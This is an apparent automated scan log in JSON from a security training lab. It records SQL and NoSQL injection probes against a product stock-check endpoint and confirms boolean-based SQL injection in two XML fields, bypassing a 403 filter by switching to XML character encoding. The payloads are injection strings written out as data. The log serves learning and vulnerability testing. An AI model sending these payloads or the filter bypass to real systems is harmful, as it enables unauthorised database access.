@@ -1,0 +1,699 @@
+{
+ "key": "sqli-xml-filter-bypass",
+ "family": "sql_injection",
+ "started_at": "2026-12-14T21:24:00+0700",
+ "instance": "https://0a2b007103ff990e80a9c1cb00db0059.web-security-academy.net",
+ "requests": [
+  {
+   "name": "kiem_ton_kho",
+   "transaction": {
+    "request": {
+     "method": "POST",
+     "url": "https://0a2b007103ff990e80a9c1cb00db0059.web-security-academy.net/product/stock",
+     "headers": {
+      "User-Agent": "Mozilla/5.0 (X11; Linux x86_64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/150.0.0.0 Safari/537.36",
+      "Accept-Encoding": "identity",
+      "Accept": "text/html,application/xhtml+xml,*/*;q=0.8",
+      "Connection": "keep-alive",
+      "Content-Type": "application/xml",
+      "Cookie": "session=[che]",
+      "Content-Length": "107",
+      "Host": "0a2b007103ff990e80a9c1cb00db0059.web-security-academy.net"
+     },
+     "body": "<?xml version=\"1.0\" encoding=\"UTF-8\"?><stockCheck><productId>1</productId><storeId>1</storeId></stockCheck>"
+    },
+    "response": {
+     "status_code": 200,
+     "length": 9,
+     "location": null
+    }
+   },
+   "inputs": [
+    {
+     "input_id": "xml:productId:1",
+     "testable": true,
+     "suggested": true,
+     "data_type": "integer"
+    },
+    {
+     "input_id": "xml:storeId:1",
+     "testable": true,
+     "suggested": true,
+     "data_type": "integer"
+    },
+    {
+     "input_id": "cookie:session:1",
+     "testable": true,
+     "suggested": false,
+     "data_type": "string"
+    },
+    {
+     "input_id": "header:User-Agent:1",
+     "testable": true,
+     "suggested": false,
+     "data_type": "string"
+    }
+   ],
+   "probes": [
+    {
+     "family": "sql_injection",
+     "input_ids": null,
+     "http": 200,
+     "elapsed_ms": 12720,
+     "response": {
+      "status": "success",
+      "findings": [
+       {
+        "weakness": "SQL Injection (boolean-based differential)",
+        "cwe": "CWE-89",
+        "severity": "high",
+        "confidence": 0.85,
+        "evidence": [
+         {
+          "location": "probe.request",
+          "description": "Probe #6 (TRUE condition (numeric)) on productId (xml): POST /product/stock → HTTP 200; baseline HTTP 200."
+         },
+         {
+          "location": "probe.request",
+          "description": "Probe #7 (FALSE condition (numeric)) on productId (xml): POST /product/stock → HTTP 400; baseline HTTP 200."
+         },
+         {
+          "location": "xml.productId",
+          "description": "Condition appended to the value: 1 AND 1=1 (true) / 1 AND 1=2 (false)"
+         },
+         {
+          "location": "probe.control",
+          "description": "TRUE/FALSE pair (string context, probes #4 and #5): the TRUE condition did not return the baseline page (HTTP 200, similarity 0.50)."
+         },
+         {
+          "location": "probe.confirmation",
+          "description": "Probe #6 (TRUE condition) returned the baseline page (HTTP 200, similarity 1.00); probe #7 (FALSE condition) returned a different page (HTTP 400, similarity 0.00). The injected condition decides the response."
+         }
+        ],
+        "explanation": "A TRUE condition appended to productId (xml) returned the baseline page and the matching FALSE condition returned a different one, so the injected condition is evaluated by the database. No error message was needed to see this.",
+        "recommendation": "Use parameterized queries or prepared statements for every value that reaches SQL; never build queries by string concatenation. Apply least-privilege DB accounts and return generic error pages while logging details server-side."
+       },
+       {
+        "weakness": "SQL Injection (boolean-based differential)",
+        "cwe": "CWE-89",
+        "severity": "high",
+        "confidence": 0.85,
+        "evidence": [
+         {
+          "location": "probe.request",
+          "description": "Probe #11 (TRUE condition (numeric)) on storeId (xml): POST /product/stock → HTTP 200; baseline HTTP 200."
+         },
+         {
+          "location": "probe.request",
+          "description": "Probe #12 (FALSE condition (numeric)) on storeId (xml): POST /product/stock → HTTP 400; baseline HTTP 200."
+         },
+         {
+          "location": "xml.storeId",
+          "description": "Condition appended to the value: 1 AND 1=1 (true) / 1 AND 1=2 (false)"
+         },
+         {
+          "location": "probe.control",
+          "description": "TRUE/FALSE pair (string context, probes #9 and #10): the TRUE condition did not return the baseline page (HTTP 200, similarity 0.50)."
+         },
+         {
+          "location": "probe.confirmation",
+          "description": "Probe #11 (TRUE condition) returned the baseline page (HTTP 200, similarity 1.00); probe #12 (FALSE condition) returned a different page (HTTP 400, similarity 0.00). The injected condition decides the response."
+         }
+        ],
+        "explanation": "A TRUE condition appended to storeId (xml) returned the baseline page and the matching FALSE condition returned a different one, so the injected condition is evaluated by the database. No error message was needed to see this.",
+        "recommendation": "Use parameterized queries or prepared statements for every value that reaches SQL; never build queries by string concatenation. Apply least-privilege DB accounts and return generic error pages while logging details server-side."
+       }
+      ],
+      "probe": {
+       "family": "sql_injection",
+       "request_budget": 12,
+       "requests_used": 12,
+       "inputs": [
+        {
+         "input_id": "xml:productId:1",
+         "tested": true,
+         "reaction": "Confirmed: TRUE/FALSE pair (numeric context)"
+        },
+        {
+         "input_id": "xml:storeId:1",
+         "tested": true,
+         "reaction": "Confirmed: TRUE/FALSE pair (numeric context)"
+        }
+       ],
+       "exchanges": [
+        {
+         "number": 1,
+         "input_id": null,
+         "profile_id": "sql_injection",
+         "probe_id": "baseline",
+         "payload": "",
+         "sent_value": "",
+         "request_line": "POST /product/stock",
+         "status_code": 200,
+         "length": 9,
+         "response_time_ms": 1029,
+         "observation": "Baseline"
+        },
+        {
+         "number": 2,
+         "input_id": "xml:productId:1",
+         "profile_id": "sql_injection",
+         "probe_id": "quote",
+         "payload": "'",
+         "sent_value": "1'",
+         "request_line": "POST /product/stock",
+         "status_code": 403,
+         "length": 17,
+         "response_time_ms": 1004,
+         "observation": "HTTP 403 (baseline 200); content differs from baseline (similarity 0.00)"
+        },
+        {
+         "number": 3,
+         "input_id": "xml:productId:1",
+         "profile_id": "sql_injection",
+         "probe_id": "quote",
+         "payload": "'",
+         "sent_value": "1'",
+         "request_line": "POST /product/stock",
+         "status_code": 200,
+         "length": 7,
+         "response_time_ms": 1130,
+         "observation": "HTTP 200 (baseline 200); content differs from baseline (similarity 0.50)"
+        },
+        {
+         "number": 4,
+         "input_id": "xml:productId:1",
+         "profile_id": "sql_injection",
+         "probe_id": "boolean_true",
+         "payload": "' AND '1'='1",
+         "sent_value": "1' AND '1'='1",
+         "request_line": "POST /product/stock",
+         "status_code": 200,
+         "length": 7,
+         "response_time_ms": 1066,
+         "observation": "HTTP 200 (baseline 200); content differs from baseline (similarity 0.50)"
+        },
+        {
+         "number": 5,
+         "input_id": "xml:productId:1",
+         "profile_id": "sql_injection",
+         "probe_id": "boolean_false",
+         "payload": "' AND '1'='2",
+         "sent_value": "1' AND '1'='2",
+         "request_line": "POST /product/stock",
+         "status_code": 200,
+         "length": 7,
+         "response_time_ms": 1088,
+         "observation": "HTTP 200 (baseline 200); content differs from baseline (similarity 0.50)"
+        },
+        {
+         "number": 6,
+         "input_id": "xml:productId:1",
+         "profile_id": "sql_injection",
+         "probe_id": "numeric_true",
+         "payload": " AND 1=1",
+         "sent_value": "1 AND 1=1",
+         "request_line": "POST /product/stock",
+         "status_code": 200,
+         "length": 9,
+         "response_time_ms": 1046,
+         "observation": "HTTP 200 (baseline 200); content matches baseline"
+        },
+        {
+         "number": 7,
+         "input_id": "xml:productId:1",
+         "profile_id": "sql_injection",
+         "probe_id": "numeric_false",
+         "payload": " AND 1=2",
+         "sent_value": "1 AND 1=2",
+         "request_line": "POST /product/stock",
+         "status_code": 400,
+         "length": 26,
+         "response_time_ms": 1050,
+         "observation": "HTTP 400 (baseline 200); content differs from baseline (similarity 0.00)"
+        },
+        {
+         "number": 8,
+         "input_id": "xml:storeId:1",
+         "profile_id": "sql_injection",
+         "probe_id": "quote",
+         "payload": "'",
+         "sent_value": "1'",
+         "request_line": "POST /product/stock",
+         "status_code": 200,
+         "length": 7,
+         "response_time_ms": 1073,
+         "observation": "HTTP 200 (baseline 200); content differs from baseline (similarity 0.50)"
+        },
+        {
+         "number": 9,
+         "input_id": "xml:storeId:1",
+         "profile_id": "sql_injection",
+         "probe_id": "boolean_true",
+         "payload": "' AND '1'='1",
+         "sent_value": "1' AND '1'='1",
+         "request_line": "POST /product/stock",
+         "status_code": 200,
+         "length": 7,
+         "response_time_ms": 1069,
+         "observation": "HTTP 200 (baseline 200); content differs from baseline (similarity 0.50)"
+        },
+        {
+         "number": 10,
+         "input_id": "xml:storeId:1",
+         "profile_id": "sql_injection",
+         "probe_id": "boolean_false",
+         "payload": "' AND '1'='2",
+         "sent_value": "1' AND '1'='2",
+         "request_line": "POST /product/stock",
+         "status_code": 200,
+         "length": 7,
+         "response_time_ms": 1084,
+         "observation": "HTTP 200 (baseline 200); content differs from baseline (similarity 0.50)"
+        },
+        {
+         "number": 11,
+         "input_id": "xml:storeId:1",
+         "profile_id": "sql_injection",
+         "probe_id": "numeric_true",
+         "payload": " AND 1=1",
+         "sent_value": "1 AND 1=1",
+         "request_line": "POST /product/stock",
+         "status_code": 200,
+         "length": 9,
+         "response_time_ms": 974,
+         "observation": "HTTP 200 (baseline 200); content matches baseline"
+        },
+        {
+         "number": 12,
+         "input_id": "xml:storeId:1",
+         "profile_id": "sql_injection",
+         "probe_id": "numeric_false",
+         "payload": " AND 1=2",
+         "sent_value": "1 AND 1=2",
+         "request_line": "POST /product/stock",
+         "status_code": 400,
+         "length": 26,
+         "response_time_ms": 1082,
+         "observation": "HTTP 400 (baseline 200); content differs from baseline (similarity 0.00)"
+        }
+       ],
+       "limitations": [
+        "HTTP 403 answered the plain payload on xml:productId:1; XML values are sent as XML character references from here on."
+       ]
+      }
+     }
+    },
+    {
+     "family": "nosql_injection",
+     "input_ids": null,
+     "http": 200,
+     "elapsed_ms": 9508,
+     "response": {
+      "status": "success",
+      "findings": [],
+      "probe": {
+       "family": "nosql_injection",
+       "request_budget": 12,
+       "requests_used": 8,
+       "inputs": [
+        {
+         "input_id": "xml:productId:1",
+         "tested": true,
+         "reaction": "No reaction to the probes"
+        },
+        {
+         "input_id": "xml:storeId:1",
+         "tested": true,
+         "reaction": "No reaction to the probes"
+        }
+       ],
+       "exchanges": [
+        {
+         "number": 1,
+         "input_id": null,
+         "profile_id": "nosql_injection",
+         "probe_id": "baseline",
+         "payload": "",
+         "sent_value": "",
+         "request_line": "POST /product/stock",
+         "status_code": 200,
+         "length": 9,
+         "response_time_ms": 2329,
+         "observation": "Baseline"
+        },
+        {
+         "number": 2,
+         "input_id": "xml:productId:1",
+         "profile_id": "nosql_injection",
+         "probe_id": "quote",
+         "payload": "'",
+         "sent_value": "1'",
+         "request_line": "POST /product/stock",
+         "status_code": 403,
+         "length": 17,
+         "response_time_ms": 1064,
+         "observation": "HTTP 403 (baseline 200); content differs from baseline (similarity 0.00)"
+        },
+        {
+         "number": 3,
+         "input_id": "xml:productId:1",
+         "profile_id": "nosql_injection",
+         "probe_id": "quote",
+         "payload": "'",
+         "sent_value": "1'",
+         "request_line": "POST /product/stock",
+         "status_code": 200,
+         "length": 7,
+         "response_time_ms": 1015,
+         "observation": "HTTP 200 (baseline 200); content differs from baseline (similarity 0.50)"
+        },
+        {
+         "number": 4,
+         "input_id": "xml:productId:1",
+         "profile_id": "nosql_injection",
+         "probe_id": "js_true",
+         "payload": "' && 1 && 'x",
+         "sent_value": "1' && 1 && 'x",
+         "request_line": "POST /product/stock",
+         "status_code": 200,
+         "length": 7,
+         "response_time_ms": 998,
+         "observation": "HTTP 200 (baseline 200); content differs from baseline (similarity 0.50)"
+        },
+        {
+         "number": 5,
+         "input_id": "xml:productId:1",
+         "profile_id": "nosql_injection",
+         "probe_id": "js_false",
+         "payload": "' && 0 && 'x",
+         "sent_value": "1' && 0 && 'x",
+         "request_line": "POST /product/stock",
+         "status_code": 200,
+         "length": 7,
+         "response_time_ms": 971,
+         "observation": "HTTP 200 (baseline 200); content differs from baseline (similarity 0.50)"
+        },
+        {
+         "number": 6,
+         "input_id": "xml:storeId:1",
+         "profile_id": "nosql_injection",
+         "probe_id": "quote",
+         "payload": "'",
+         "sent_value": "1'",
+         "request_line": "POST /product/stock",
+         "status_code": 200,
+         "length": 7,
+         "response_time_ms": 1048,
+         "observation": "HTTP 200 (baseline 200); content differs from baseline (similarity 0.50)"
+        },
+        {
+         "number": 7,
+         "input_id": "xml:storeId:1",
+         "profile_id": "nosql_injection",
+         "probe_id": "js_true",
+         "payload": "' && 1 && 'x",
+         "sent_value": "1' && 1 && 'x",
+         "request_line": "POST /product/stock",
+         "status_code": 200,
+         "length": 7,
+         "response_time_ms": 1034,
+         "observation": "HTTP 200 (baseline 200); content differs from baseline (similarity 0.50)"
+        },
+        {
+         "number": 8,
+         "input_id": "xml:storeId:1",
+         "profile_id": "nosql_injection",
+         "probe_id": "js_false",
+         "payload": "' && 0 && 'x",
+         "sent_value": "1' && 0 && 'x",
+         "request_line": "POST /product/stock",
+         "status_code": 200,
+         "length": 7,
+         "response_time_ms": 1023,
+         "observation": "HTTP 200 (baseline 200); content differs from baseline (similarity 0.50)"
+        }
+       ],
+       "limitations": [
+        "HTTP 403 answered the plain payload on xml:productId:1; XML values are sent as XML character references from here on."
+       ]
+      }
+     }
+    }
+   ]
+  },
+  {
+   "name": "trang_san_pham",
+   "transaction": {
+    "request": {
+     "method": "GET",
+     "url": "https://0a2b007103ff990e80a9c1cb00db0059.web-security-academy.net/product?productId=1",
+     "headers": {
+      "User-Agent": "Mozilla/5.0 (X11; Linux x86_64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/150.0.0.0 Safari/537.36",
+      "Accept-Encoding": "identity",
+      "Accept": "text/html,application/xhtml+xml,*/*;q=0.8",
+      "Connection": "keep-alive",
+      "Cookie": "session=[che]",
+      "Host": "0a2b007103ff990e80a9c1cb00db0059.web-security-academy.net"
+     },
+     "body": null
+    },
+    "response": {
+     "status_code": 200,
+     "length": 4753,
+     "location": null
+    }
+   },
+   "inputs": [
+    {
+     "input_id": "query:productId:1",
+     "testable": true,
+     "suggested": true,
+     "data_type": "integer"
+    },
+    {
+     "input_id": "cookie:session:1",
+     "testable": true,
+     "suggested": false,
+     "data_type": "string"
+    },
+    {
+     "input_id": "header:User-Agent:1",
+     "testable": true,
+     "suggested": false,
+     "data_type": "string"
+    }
+   ],
+   "probes": [
+    {
+     "family": "sql_injection",
+     "input_ids": null,
+     "http": 200,
+     "elapsed_ms": 6284,
+     "response": {
+      "status": "success",
+      "findings": [],
+      "probe": {
+       "family": "sql_injection",
+       "request_budget": 12,
+       "requests_used": 6,
+       "inputs": [
+        {
+         "input_id": "query:productId:1",
+         "tested": true,
+         "reaction": "No reaction to the probes"
+        }
+       ],
+       "exchanges": [
+        {
+         "number": 1,
+         "input_id": null,
+         "profile_id": "sql_injection",
+         "probe_id": "baseline",
+         "payload": "",
+         "sent_value": "",
+         "request_line": "GET /product?productId=1",
+         "status_code": 200,
+         "length": 4753,
+         "response_time_ms": 1049,
+         "observation": "Baseline"
+        },
+        {
+         "number": 2,
+         "input_id": "query:productId:1",
+         "profile_id": "sql_injection",
+         "probe_id": "quote",
+         "payload": "'",
+         "sent_value": "1'",
+         "request_line": "GET /product?productId=1%27",
+         "status_code": 400,
+         "length": 20,
+         "response_time_ms": 993,
+         "observation": "HTTP 400 (baseline 200); content differs from baseline (similarity 0.00)"
+        },
+        {
+         "number": 3,
+         "input_id": "query:productId:1",
+         "profile_id": "sql_injection",
+         "probe_id": "boolean_true",
+         "payload": "' AND '1'='1",
+         "sent_value": "1' AND '1'='1",
+         "request_line": "GET /product?productId=1%27+AND+%271%27%3D%271",
+         "status_code": 400,
+         "length": 20,
+         "response_time_ms": 1022,
+         "observation": "HTTP 400 (baseline 200); content differs from baseline (similarity 0.00)"
+        },
+        {
+         "number": 4,
+         "input_id": "query:productId:1",
+         "profile_id": "sql_injection",
+         "probe_id": "boolean_false",
+         "payload": "' AND '1'='2",
+         "sent_value": "1' AND '1'='2",
+         "request_line": "GET /product?productId=1%27+AND+%271%27%3D%272",
+         "status_code": 400,
+         "length": 20,
+         "response_time_ms": 1006,
+         "observation": "HTTP 400 (baseline 200); content differs from baseline (similarity 0.00)"
+        },
+        {
+         "number": 5,
+         "input_id": "query:productId:1",
+         "profile_id": "sql_injection",
+         "probe_id": "numeric_true",
+         "payload": " AND 1=1",
+         "sent_value": "1 AND 1=1",
+         "request_line": "GET /product?productId=1+AND+1%3D1",
+         "status_code": 400,
+         "length": 20,
+         "response_time_ms": 1149,
+         "observation": "HTTP 400 (baseline 200); content differs from baseline (similarity 0.00)"
+        },
+        {
+         "number": 6,
+         "input_id": "query:productId:1",
+         "profile_id": "sql_injection",
+         "probe_id": "numeric_false",
+         "payload": " AND 1=2",
+         "sent_value": "1 AND 1=2",
+         "request_line": "GET /product?productId=1+AND+1%3D2",
+         "status_code": 400,
+         "length": 20,
+         "response_time_ms": 1040,
+         "observation": "HTTP 400 (baseline 200); content differs from baseline (similarity 0.00)"
+        }
+       ],
+       "limitations": []
+      }
+     }
+    },
+    {
+     "family": "nosql_injection",
+     "input_ids": null,
+     "http": 200,
+     "elapsed_ms": 6044,
+     "response": {
+      "status": "success",
+      "findings": [],
+      "probe": {
+       "family": "nosql_injection",
+       "request_budget": 12,
+       "requests_used": 6,
+       "inputs": [
+        {
+         "input_id": "query:productId:1",
+         "tested": true,
+         "reaction": "No reaction to the probes"
+        }
+       ],
+       "exchanges": [
+        {
+         "number": 1,
+         "input_id": null,
+         "profile_id": "nosql_injection",
+         "probe_id": "baseline",
+         "payload": "",
+         "sent_value": "",
+         "request_line": "GET /product?productId=1",
+         "status_code": 200,
+         "length": 4753,
+         "response_time_ms": 1053,
+         "observation": "Baseline"
+        },
+        {
+         "number": 2,
+         "input_id": "query:productId:1",
+         "profile_id": "nosql_injection",
+         "probe_id": "quote",
+         "payload": "'",
+         "sent_value": "1'",
+         "request_line": "GET /product?productId=1%27",
+         "status_code": 400,
+         "length": 20,
+         "response_time_ms": 954,
+         "observation": "HTTP 400 (baseline 200); content differs from baseline (similarity 0.00)"
+        },
+        {
+         "number": 3,
+         "input_id": "query:productId:1",
+         "profile_id": "nosql_injection",
+         "probe_id": "js_true",
+         "payload": "' && 1 && 'x",
+         "sent_value": "1' && 1 && 'x",
+         "request_line": "GET /product?productId=1%27+%26%26+1+%26%26+%27x",
+         "status_code": 400,
+         "length": 20,
+         "response_time_ms": 970,
+         "observation": "HTTP 400 (baseline 200); content differs from baseline (similarity 0.00)"
+        },
+        {
+         "number": 4,
+         "input_id": "query:productId:1",
+         "profile_id": "nosql_injection",
+         "probe_id": "js_false",
+         "payload": "' && 0 && 'x",
+         "sent_value": "1' && 0 && 'x",
+         "request_line": "GET /product?productId=1%27+%26%26+0+%26%26+%27x",
+         "status_code": 400,
+         "length": 20,
+         "response_time_ms": 997,
+         "observation": "HTTP 400 (baseline 200); content differs from baseline (similarity 0.00)"
+        },
+        {
+         "number": 5,
+         "input_id": "query:productId:1",
+         "profile_id": "nosql_injection",
+         "probe_id": "operator_ne",
+         "payload": "[$ne]",
+         "sent_value": "productId[$ne]=f6de0d15",
+         "request_line": "GET /product?productId%5B%24ne%5D=f6de0d15",
+         "status_code": 400,
+         "length": 30,
+         "response_time_ms": 983,
+         "observation": "HTTP 400 (baseline 200); content differs from baseline (similarity 0.00)"
+        },
+        {
+         "number": 6,
+         "input_id": "query:productId:1",
+         "profile_id": "nosql_injection",
+         "probe_id": "operator_eq",
+         "payload": "[$eq]",
+         "sent_value": "productId[$eq]=f6de0d15",
+         "request_line": "GET /product?productId%5B%24eq%5D=f6de0d15",
+         "status_code": 400,
+         "length": 30,
+         "response_time_ms": 1073,
+         "observation": "HTTP 400 (baseline 200); content differs from baseline (similarity 0.00)"
+        }
+       ],
+       "limitations": []
+      }
+     }
+    }
+   ]
+  }
+ ],
+ "finished_at": "2026-12-14T21:24:39+0700",
+ "mode": "mac_dinh"
+}
